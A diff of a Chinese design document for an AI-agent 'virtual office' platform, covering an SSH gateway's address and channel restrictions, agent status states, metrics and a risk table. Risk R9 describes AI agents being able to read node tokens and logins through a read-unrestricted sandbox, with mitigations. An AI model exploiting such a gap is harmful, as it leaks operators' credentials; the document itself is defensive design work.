 - **后段 SSH**：第一个 channel 打开时，按库里**最新**的配置经 `server/internal/sshdial`（`Policy.Dial`：每次拨号前重新解析并校验地址，挡回环、链路本地、云元数据、100.64.0.0/10、主节点内网，管理员可在 `ssh_allowed_private_cidrs` 放行）拨号（一个前段连接对应一个后段连接）。host key 必须等于用户确认过的 `host_key`，而且它的 MAC（`credvault.HostKeyMACData`）要能验过，否则不拨号，提示用户先在设置里“测试连接”；拨通后看到的 host key 不一致，就在发送凭证之前断开，记 `host_key_mismatch`（含新旧指纹）。登录用解开的密码（同时作为 keyboard-interactive 唯一一个不回显问题的回答）或私钥（加口令）。
 - **转发的范围**：`exec`、`shell` + `pty-req`、`window-change`、`signal`，`env` 只放行 `LANG` / `LC_*`，子系统只放行 `sftp`（scp / rsync 都能用）。端口转发（`direct-tcpip`、`tcpip-forward`）、agent 转发、X11 和其他子系统一律拒绝，记 `denied`。目标发来的 `exit-status` / `exit-signal` 原样转回。
 - **限额与超时**（`sshgw.Config`，§5.7 的简化版，按副本计数）：每会话 4 条、每台服务器 8 条、每项目 16 条，每条连接最多同时 16 个 channel；前段握手 15 秒，后段拨号加登录 20 秒；空闲 30 分钟断开，单条最长 6 小时；两段都每 30 秒发一次 `keepalive@openssh.com`，WebSocket 每 30 秒 ping 一次。
@@ -590,7 +578,7 @@ session.event {kind: turn_started|turn_ended|tool_started|tool_ended|thinking|te
                compacting|rate_limited|error|subagent_started|subagent_stopped, tool?, category?, summary?}
    │ WS（seq + ACK，可重放）
    ▼
-控制台 status 引擎 ◄── 任务板事件（claimed / done）、审批/提问（open / closed）、节点上下线、set_status
+控制台 status 引擎 ◄── 审批/提问（open / closed）、节点上下线、set_status
    │ 状态机（下表），去抖 800 ms（避免一次 Read 闪一下）
    ▼
 at_status_events（落库） → at_employee_status（每员工最新一行，upsert） → Valkey PUBLISH project:<pid>
@@ -612,13 +600,13 @@ SSE event: status → 网页办公室
 | `broken` | 会话错误未恢复（`session.error`、认证失败、连续崩溃） |
 | `raising_hand` | 该员工有 open 的审批或阻塞型提问（user 或 lead） |
 | `queued` | 有消息或任务要处理，但节点活跃会话数已满，守护进程把它排在队里（`session.state queued`，办公室显示“排队等工位”）；子状态 `no_runtime`：没有候选节点装好并登录了它的运行时（CLI），会话暂存在控制台，气泡写原因，节点登录后自动开出（data-model.md §2.7） |
-| `walking_to_board` → `claiming` → `returning` | `task.claimed` 之后的固定动画序列（时长由布局 JSON 的路径长度决定，控制台只发一次 `claimed`，动画在前端播放；状态表里记 `claiming`） |
 | `typing` / `reading` / `running` | 最近一个 `tool_started` 的类别为 edit / read / shell（`running` 带子类：测试、提交、看 CI） |
 | `thinking` | 回合进行中、没有工具在跑 |
-| `waiting` | 有已领取任务但依赖未满足 / 在合并队列等 CI / 等审查 |
-| `idle` | 无任务、无回合 |
+| `idle` | 无回合 |
 
-`set_status(text, kind?)` 只改气泡文字（保留 10 分钟或到下一次 set_status / 任务变化），不改状态和位置。员工提示里要求“切换工作内容时调用 set_status，用一句中文描述在干什么”。没有 set_status 时气泡由平台生成（“改 PlanList.tsx”“跑 pytest”“领取 t8 …”）。
+子代理 run 不写员工状态表（run 的 id 直接忽略），办公室按 `runs`（未结束的 run）显示工位，标签 `dev · a17`（[subagents.md](subagents.md) §7）。旧的任务子状态（`walking_to_board` / `claiming` / `returning`、等依赖、等合并队列）随任务机制删除。
+
+`set_status(text, kind?)` 只改气泡文字（保留 10 分钟或到下一次 set_status），不改状态和位置。员工提示里要求“切换工作内容时调用 set_status，用一句中文描述在干什么”。没有 set_status 时气泡由平台生成（“改 PlanList.tsx”“跑 pytest”）。
 
 ### 11.4 实时扇出与回放
 
@@ -650,7 +638,7 @@ SSE event: status → 网页办公室
 ## 13. 可观测性
 
 - **日志**：控制台 `slog` JSON，每条带 `request_id`、`user_id`、`project_id`、`thread_no`、`node_id`、`session_id`；守护进程 `pino` 同字段，关键日志（会话崩溃、认证失败、协议错误）也通过 `log` 消息回传控制台，存 `at_node_logs`（保留 7 天），节点页可看。
-- **指标**（Prometheus）：HTTP 延迟/错误、SSE 连接数、节点在线数、WS 消息速率与 ACK 延迟、发件箱积压、活跃/停放会话数、回合时长、审批等待时长、任务池等待时长、合并队列时长、CI 结果、GitHub API 剩余额度、Agent SDK `rate_limit_event` 次数、按员工/项目的估算费用（`total_cost_usd`）和 token 用量。
+- **指标**（Prometheus）：HTTP 延迟/错误、SSE 连接数、节点在线数、WS 消息速率与 ACK 延迟、发件箱积压、活跃/停放会话数、回合时长、审批等待时长、子代理排队时长、merge_branch 时长、CI 结果、GitHub API 剩余额度、Agent SDK `rate_limit_event` 次数、按员工/项目的估算费用（`total_cost_usd`）和 token 用量。
 - **成本**：`result` 里的费用和 usage 落 `at_usage`（按会话/回合），项目首页显示本讨论串估算花费（订阅账号下只是估算，界面写明）。
 - **追踪**（可选）：OTel，HTTP → 引擎 → 节点命令用 `trace_id` 贯通（协议信封里带 `trace`）。
 - **健康**：`/healthz`（进程活着）、`/readyz`（PG、Valkey 可用、迁移版本匹配）。
@@ -762,7 +750,7 @@ Go 接管的、在 Python 内存里有副作用的接口，**先写库，再同�
 | R9 | 员工与守护进程同机运行，可能读到节点令牌和运行时登录；Codex 沙箱只限写不限读 | 凭证泄露 | 隔离级别（§10.3）：推荐 `agent_user`；`sandbox` 级别靠 Claude Bash 沙箱 + 路径拒绝，Codex 员工只派到 `agent_user`/`isolated` 节点；员工令牌按仓库缩小（2026-11-17 起能推送非保护分支、开 PR，保护分支靠 pre-push 钩子和 GitHub 规则集，§8.1、§10.4）。P3 实测 Claude 沙箱的 `denyRead` 对子进程生效、`CLAUDE_CONFIG_DIR` 指向员工不可读目录时 claude 仍能登录；若 Codex 后续支持限制读路径，再放宽 `sandbox` 级别对 Codex 的限制 |
 | R10 | 一个项目的事件写入用 `at_projects.event_seq` 行锁串行化 | 高频状态事件时的写吞吐 | 状态去抖 800 ms、事件插入放在事务最后；P5 压测（单项目 30 员工）若锁等待明显，改为“IDENTITY + 安全窗口重读（`seq > last − 200` 且客户端按 id 去重）” |
 | Q1 | 每个讨论串的成员是否允许跨项目共享节点额度上限？ | — | 先按节点 `max_active_sessions` 全局限制，不分项目 |
-| Q2 | 审查岗是独立会话还是组长兼任？ | — | 默认岗位模板里可选 `review` 岗；没有审查岗时审查关卡由组长执行（组长只读，正好） |
+| Q2 | 审查岗是独立会话还是组长兼任？ | — | #119 起平台不审查：组长要审查时起只读 run（定义可以是 `review` 岗） |
 | Q3 | 统筹和组长默认模型、成员默认模型 | 成本 | 默认都用 `claude-opus-5-5`（与 v1 约定一致）；没有模型列表，每个岗位（含统筹和组长）在岗位配置里手填模型，项目可以指定覆盖（data-model.md §2.12）。/model 只对成员生效，统筹和组长的模型在岗位配置或项目设置里改 |
 | Q4 | 项目记忆的上限和摘要方式 | 提示长度 | 已定（§6.7）：记忆按文件存，只注入 MEMORY.md（200 行 / 12 KB），细节按需 `memory_read`；超出时提示员工精简 MEMORY.md |
 | Q5 | 办公室布局是全站一个还是每项目可覆盖 | — | 两者都支持：文件提供默认，项目设置可选择/覆盖（`office-layout.md` §7） |
